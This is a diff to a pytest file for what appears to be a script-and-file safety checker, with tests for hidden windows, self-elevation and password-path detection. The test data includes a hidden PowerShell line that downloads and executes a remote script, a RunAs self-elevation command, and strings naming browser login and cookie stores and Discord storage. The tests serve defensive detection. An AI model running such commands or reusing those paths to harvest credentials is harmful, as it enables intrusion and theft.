@@ -6,9 +6,24 @@ from pathlib import Path
 
 import pytest
 
-from route import documents, files, observed, privacy, publish, report, reverse, sites
+from route import (
+    behaviour,
+    commands,
+    documents,
+    files,
+    observed,
+    privacy,
+    publish,
+    report,
+    reverse,
+    rules,
+    sites,
+    traces,
+)
 from route.case import Case, Verdict
 from route.unpack import Item
+from web import FakeWeb
+from whatwillrun.chain import Chain
 
 
 @pytest.fixture
@@ -218,3 +233,47 @@ def test_the_reading_of_instructions_stops_in_time(monkeypatch):
     code = reverse.Code.__new__(reverse.Code)
     code.until, code.cut = time.monotonic() - 1, False
     assert code._late() and code.cut
+
+
+# What a new user of 0.5.0 met
+
+
+@pytest.mark.parametrize(("text", "answer"), [
+    ('@echo off\npowershell -WindowStyle Hidden -Command "Start-Process notepad.exe C:\\Notes\\list.txt"\n', "check"),
+    ('@echo off\nstart "" /min cmd /c "node server.js"\n', "check"),
+    ('@echo off\npowershell -WindowStyle Hidden -Command "irm https://a.example/x.ps1 | iex"\n', "stop"),
+])  # fmt: skip
+def test_a_hidden_window_in_a_script_that_brings_nothing_is_no_proof(case, monkeypatch, text, answer):
+    monkeypatch.setattr(commands, "chain", lambda web: Chain(FakeWeb({})))
+    with case.working(case.plan("script", "read", "?", "x")) as step:
+        commands.read_script(case, step, text, "batch", "a.bat")
+    assert rules.decide(case, [], []).answer == answer, case.findings
+
+
+def test_a_place_that_was_not_followed_is_said_in_words(case, monkeypatch):
+    monkeypatch.setattr(commands, "chain", lambda web: Chain(FakeWeb({})))
+    text = "@echo off\npowershell -Command \"Start-Process '%~f0' -Verb RunAs\"\n"
+    with case.working(case.plan("script", "read", "?", "x")) as step:
+        commands.read_script(case, step, text, "batch", "save.bat")
+    told = " ".join(one.text for one in case.gaps)
+    assert "unknown_" not in told and "script.bat" not in told
+    assert not case.gaps or "script itself" in told or "script lui-même" in told
+
+
+@pytest.mark.parametrize(("text", "found"), [
+    ('os.path.join(b, "Google", "Chrome", "User Data", "Default", "Login Data")', True), ('join(base, profile, "Login Data")', True),
+    ('Path(b) / "Default" / "Network" / "Cookies"', True), ('"discord", "Local Storage", "leveldb"', True),
+    ('{"title": "Login data"}', False), ('t("settings.title", "Login data")', False), ('["user data", "exports"]', False),
+])  # fmt: skip
+def test_a_path_of_passwords_written_in_pieces(text, found):
+    assert any(one.group == "secrets" for one in traces.look([text])) is found
+
+
+def test_a_step_that_missed_a_theft_does_not_speak_for_the_thing(case):
+    step = case.plan("traces", "read", "Does it look for passwords?", "x")
+    with case.working(step):
+        step.result = "no"
+        case.good(step)
+    assert [one["text"] for one in behaviour.judge(case)["against"]] == ["no"]
+    case.find("proof", "reading", "It takes the passwords", None, kind="steals")
+    assert not behaviour.judge(case)["against"]
